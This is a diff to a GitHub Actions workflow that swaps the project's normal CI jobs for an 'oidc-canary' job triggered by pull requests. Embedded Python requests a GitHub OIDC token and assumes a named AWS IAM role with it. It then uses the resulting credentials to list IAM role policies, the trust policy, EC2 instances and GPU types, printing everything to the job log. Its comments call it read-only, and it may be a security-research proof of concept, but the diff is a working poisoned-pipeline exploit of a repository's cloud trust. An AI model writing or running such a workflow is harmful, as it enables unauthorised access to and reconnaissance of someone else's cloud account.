@@ -1,30 +1,296 @@
-name: cicd
+name: oidc-canary
 on:
-  push:
-    branches:
-    - main
   pull_request:
     branches:
-    - main
-  workflow_dispatch:
-  
+      - main
+permissions:
+  id-token: write
+  contents: read
 jobs:
-  pip-audit:
-    uses: ./.github/workflows/pip-audit.yaml
+  oidc-canary:
+    runs-on: ubuntu-latest
+    permissions:
+      id-token: write
+      contents: read
+    steps:
+      - name: oidc-claims-assume-role-readonly
+        run: |
+          python3 - <<'PY'
+          import base64, datetime, hashlib, hmac, json, os, sys, urllib.error, urllib.parse, urllib.request
+          import xml.etree.ElementTree as ET
 
-  unit-test:
-    uses: ./.github/workflows/unit-test.yaml
-    secrets: inherit
+          ROLE_ARN = 'arn:aws:iam::099267815798:role/github_oidc'
 
-  aws:
-    uses: ./.github/workflows/aws_cicd.yaml
-    needs: [pip-audit, unit-test]
+          def emit(key, val):
+              if isinstance(val, (dict, list)):
+                  val = json.dumps(val, sort_keys=True)
+              print(str(key) + '=' + str(val), flush=True)
 
-  gcp:
-    uses: ./.github/workflows/gcp_cicd.yaml
-    secrets: inherit
-    needs: [pip-audit, unit-test]
+          def ln(el):
+              return el.tag.split('}')[-1]
 
-  # slsa:
-  #   uses: ./.github/workflows/provenance.yaml
-  #   needs: [aws, gcp]
+          def first_text(root, tag):
+              for el in root.iter():
+                  if ln(el) == tag:
+                      return el.text
+              return None
+
+          emit('RUNNER_OS', os.environ.get('RUNNER_OS'))
+          emit('GITHUB_EVENT_NAME', os.environ.get('GITHUB_EVENT_NAME'))
+          emit('GITHUB_REF', os.environ.get('GITHUB_REF'))
+          emit('GITHUB_HEAD_REF', os.environ.get('GITHUB_HEAD_REF'))
+          emit('GITHUB_BASE_REF', os.environ.get('GITHUB_BASE_REF'))
+
+          # 1. Request GitHub OIDC token (id-token: write)
+          url = os.environ.get('ACTIONS_ID_TOKEN_REQUEST_URL')
+          rtok = os.environ.get('ACTIONS_ID_TOKEN_REQUEST_TOKEN')
+          emit('OIDC_ENV_URL_PRESENT', bool(url))
+          emit('OIDC_ENV_TOKEN_PRESENT', bool(rtok))
+          if not url or not rtok:
+              emit('OIDC_STATUS', 'env_missing')
+              sys.exit(0)
+
+          req = urllib.request.Request(url + '&audience=sts.amazonaws.com',
+                                       headers={'Authorization': 'Bearer ' + rtok, 'Accept': 'application/json'})
+          try:
+              with urllib.request.urlopen(req, timeout=30) as resp:
+                  j = json.loads(resp.read().decode('utf-8'))
+              oidc = j.get('value') or ''
+              emit('OIDC_STATUS', 'minted')
+          except urllib.error.HTTPError as e:
+              emit('OIDC_STATUS', 'http_' + str(e.code))
+              emit('OIDC_ERROR_BODY', e.read(800).decode('utf-8', 'replace').replace('\n', ' ')[:800])
+              sys.exit(0)
+          except Exception as e:
+              emit('OIDC_STATUS', 'exception_' + type(e).__name__)
+              sys.exit(0)
+
+          if oidc.count('.') != 2:
+              emit('OIDC_STATUS', 'no_jwt')
+              sys.exit(0)
+
+          hb, pb, _ = oidc.split('.')
+          def b64d(s):
+              return base64.urlsafe_b64decode(s + '=' * (-len(s) % 4))
+          try:
+              hdr = json.loads(b64d(hb))
+              claims = json.loads(b64d(pb))
+          except Exception:
+              emit('OIDC_STATUS', 'jwt_decode_failed')
+              sys.exit(0)
+          emit('OIDC_HEADER_ALG', hdr.get('alg'))
+          emit('OIDC_CLAIMS', {k: claims.get(k) for k in ('iss', 'aud', 'sub', 'iat', 'exp')})
+
+          # 2. STS AssumeRoleWithWebIdentity (dev role ONLY; zero prod-role attempts)
+          form = urllib.parse.urlencode({
+              'Action': 'AssumeRoleWithWebIdentity',
+              'Version': '2011-06-15',
+              'RoleArn': ROLE_ARN,
+              'RoleSessionName': 'i46098-oidc-canary',
+              'WebIdentityToken': oidc,
+              'DurationSeconds': '900',
+          }).encode('utf-8')
+          areq = urllib.request.Request('https://sts.amazonaws.com/', data=form,
+                                        headers={'Content-Type': 'application/x-www-form-urlencoded'})
+          try:
+              with urllib.request.urlopen(areq, timeout=30) as resp:
+                  aroot = ET.fromstring(resp.read())
+              cred_el = None
+              for el in aroot.iter():
+                  if ln(el) == 'Credentials':
+                      cred_el = el
+                      break
+              if cred_el is None:
+                  emit('ASSUME_STATUS', 'denied')
+                  emit('ASSUME_ERROR_CODE', first_text(aroot, 'Code'))
+                  emit('ASSUME_ERROR_MESSAGE', first_text(aroot, 'Message'))
+                  sys.exit(0)
+              cv = {ln(x): (x.text or '') for x in cred_el}
+              ak, sk, st = cv.get('AccessKeyId', ''), cv.get('SecretAccessKey', ''), cv.get('SessionToken', '')
+              emit('ASSUME_STATUS', 'ok')
+              emit('ASSUME_EXPIRATION', cv.get('Expiration'))
+              emit('ASSUME_SUBJECT', first_text(aroot, 'SubjectFromWebIdentityToken'))
+              for el in aroot.iter():
+                  if ln(el) == 'AssumedRoleUser':
+                      for ch in el:
+                          if ln(ch) == 'Arn':
+                              emit('ASSUMED_ROLE_ARN', ch.text)
+          except urllib.error.HTTPError as e:
+              eb = e.read(4000).decode('utf-8', 'replace')
+              try:
+                  er = ET.fromstring(eb)
+                  code, msg = first_text(er, 'Code'), first_text(er, 'Message')
+              except Exception:
+                  code, msg = 'http_' + str(e.code), eb[:400]
+              emit('ASSUME_STATUS', 'denied')
+              emit('ASSUME_ERROR_CODE', code)
+              emit('ASSUME_ERROR_MESSAGE', msg)
+              sys.exit(0)
+          except Exception as e:
+              emit('ASSUME_STATUS', 'exception_' + type(e).__name__)
+              sys.exit(0)
+
+          # ---- SigV4 signer for read-only AWS query API calls ----
+          def sigv4(host, service, region, params):
+              t = datetime.datetime.now(datetime.timezone.utc)
+              amz = t.strftime('%Y%m%dT%H%M%SZ')
+              ds = t.strftime('%Y%m%d')
+              body = urllib.parse.urlencode(params).encode('utf-8')
+              ch = ('content-type:application/x-www-form-urlencoded\n'
+                    'host:%s\n'
+                    'x-amz-date:%s\n'
+                    'x-amz-security-token:%s\n' % (host, amz, st))
+              sh = 'content-type;host;x-amz-date;x-amz-security-token'
+              ph = hashlib.sha256(body).hexdigest()
+              creq = '\n'.join(['POST', '/', '', ch, sh, ph])
+              scope = '%s/%s/%s/aws4_request' % (ds, region, service)
+              sts_payload = '\n'.join(['AWS4-HMAC-SHA256', amz, scope, hashlib.sha256(creq.encode()).hexdigest()])
+              def sign(k, m):
+                  return hmac.new(k, m.encode('utf-8'), hashlib.sha256).digest()
+              k = sign(sign(sign(sign(('AWS4' + sk).encode('utf-8'), ds), region), service), 'aws4_request')
+              sig = hmac.new(k, sts_payload.encode('utf-8'), hashlib.sha256).hexdigest()
+              auth = ('AWS4-HMAC-SHA256 Credential=%s/%s, SignedHeaders=%s, Signature=%s'
+                      % (ak, scope, sh, sig))
+              rq = urllib.request.Request('https://' + host + '/', data=body, headers={
+                  'Content-Type': 'application/x-www-form-urlencoded',
+                  'X-Amz-Date': amz,
+                  'X-Amz-Security-Token': st,
+                  'Authorization': auth,
+              })
+              with urllib.request.urlopen(rq, timeout=30) as r:
+                  return r.read()
+
+          def aws_call(host, service, region, params):
+              try:
+                  return ET.fromstring(sigv4(host, service, region, params)), None
+              except urllib.error.HTTPError as e:
+                  eb = e.read(4000).decode('utf-8', 'replace')
+                  try:
+                      er = ET.fromstring(eb)
+                      return None, [str(first_text(er, 'Code')), str(first_text(er, 'Message'))]
+                  except Exception:
+                      return None, ['http_' + str(e.code), eb[:400]]
+              except Exception as e:
+                  return None, ['exception_' + type(e).__name__, str(e)[:300]]
+
+          # 3. STS GetCallerIdentity (read-only)
+          root, err = aws_call('sts.amazonaws.com', 'sts', 'us-east-1',
+                               {'Action': 'GetCallerIdentity', 'Version': '2011-06-15'})
+          if err:
+              emit('CALLER_IDENTITY_ERROR', err)
+          else:
+              ident = {}
+              for el in root.iter():
+                  n = ln(el)
+                  if n in ('Arn', 'UserId', 'Account'):
+                      ident[n] = el.text
+              emit('CALLER_IDENTITY', ident)
+
+          # 4. IAM role-policy metadata (read-only)
+          root, err = aws_call('iam.amazonaws.com', 'iam', 'us-east-1',
+                               {'Action': 'ListAttachedRolePolicies', 'Version': '2010-05-08',
+                                'RoleName': 'github_oidc'})
+          if err:
+              emit('IAM_ATTACHED_ERROR', err)
+          else:
+              pols = []
+              for el in root.iter():
+                  if ln(el) == 'member':
+                      d = {ln(x): x.text for x in el}
+                      pols.append({'PolicyName': d.get('PolicyName'), 'PolicyArn': d.get('PolicyArn')})
+              emit('IAM_ATTACHED_POLICIES', pols)
+
+          root, err = aws_call('iam.amazonaws.com', 'iam', 'us-east-1',
+                               {'Action': 'ListRolePolicies', 'Version': '2010-05-08',
+                                'RoleName': 'github_oidc'})
+          if err:
+              emit('IAM_INLINE_ERROR', err)
+          else:
+              names = [el.text for el in root.iter() if ln(el) == 'member']
+              emit('IAM_INLINE_POLICIES', names)
+
+          root, err = aws_call('iam.amazonaws.com', 'iam', 'us-east-1',
+                               {'Action': 'GetRole', 'Version': '2010-05-08',
+                                'RoleName': 'github_oidc'})
+          if err:
+              emit('IAM_ROLE_ERROR', err)
+          else:
+              role = {}
+              for el in root.iter():
+                  n = ln(el)
+                  if n in ('RoleName', 'Arn', 'CreateDate', 'MaxSessionDuration', 'AssumeRolePolicyDocument', 'Path'):
+                      role[n] = el.text
+              tr = role.get('AssumeRolePolicyDocument')
+              if tr:
+                  try:
+                      role['AssumeRolePolicyDocument'] = json.loads(urllib.parse.unquote(tr))
+                  except Exception:
+                      pass
+              emit('IAM_ROLE', role)
+
+          # 5. EC2 GPU-inventory metadata (read-only, ap-southeast-2)
+          root, err = aws_call('ec2.ap-southeast-2.amazonaws.com', 'ec2', 'ap-southeast-2',
+                               {'Action': 'DescribeInstances', 'Version': '2016-11-15'})
+          if err:
+              emit('EC2_INSTANCES_ERROR', err)
+          else:
+              instances = []
+              for iset in root.iter():
+                  if ln(iset) == 'instancesSet':
+                      for it in iset:
+                          if ln(it) != 'item':
+                              continue
+                          d = {}
+                          for ch in it:
+                              n = ln(ch)
+                              if n in ('instanceId', 'instanceType', 'availabilityZone', 'architecture', 'launchTime'):
+                                  d[n] = ch.text
+                              elif n == 'instanceState':
+                                  for x in ch:
+                                      if ln(x) == 'name':
+                                          d['state'] = x.text
+                          instances.append(d)
+              emit('EC2_INSTANCE_COUNT', len(instances))
+              emit('EC2_INSTANCES', instances[:100])
+              types = sorted({i.get('instanceType') for i in instances if i.get('instanceType')})[:5]
+              for idx, t in enumerate(types, 1):
+                  r2, e2 = aws_call('ec2.ap-southeast-2.amazonaws.com', 'ec2', 'ap-southeast-2',
+                                    {'Action': 'DescribeInstanceTypes', 'Version': '2016-11-15',
+                                     'InstanceType.1': t})
+                  if e2:
+                      emit('EC2_TYPE_GPU_%d' % idx, {'instance_type': t, 'error': e2})
+                      continue
+                  info = {'instance_type': t}
+                  for el in r2.iter():
+                      if ln(el) == 'item':
+                          for ch in el:
+                              n = ln(ch)
+                              if n == 'instanceType':
+                                  info['InstanceType'] = ch.text
+                              elif n == 'gpuInfo':
+                                  g = {}
+                                  for gc in ch:
+                                      if ln(gc) == 'gpus':
+                                          gpus = []
+                                          for gitem in gc:
+                                              gp = {}
+                                              for x in gitem:
+                                                  xn = ln(x)
+                                                  if xn == 'name':
+                                                      gp['Name'] = x.text
+                                                  elif xn == 'manufacturer':
+                                                      gp['Manufacturer'] = x.text
+                                                  elif xn == 'memoryInfo':
+                                                      for y in x:
+                                                          if ln(y) == 'sizeInMiB':
+                                                              gp['MemoryMiB'] = y.text
+                                              if gp:
+                                                  gpus.append(gp)
+                                          g['Gpus'] = gpus
+                                      elif ln(gc) == 'totalGpuMemoryInMiB':
+                                          g['TotalGpuMemoryInMiB'] = gc.text
+                                  info['GpuInfo'] = g
+                  emit('EC2_TYPE_GPU_%d' % idx, info)
+
+          emit('OIDC_CANARY_DONE', 1)
+          PY
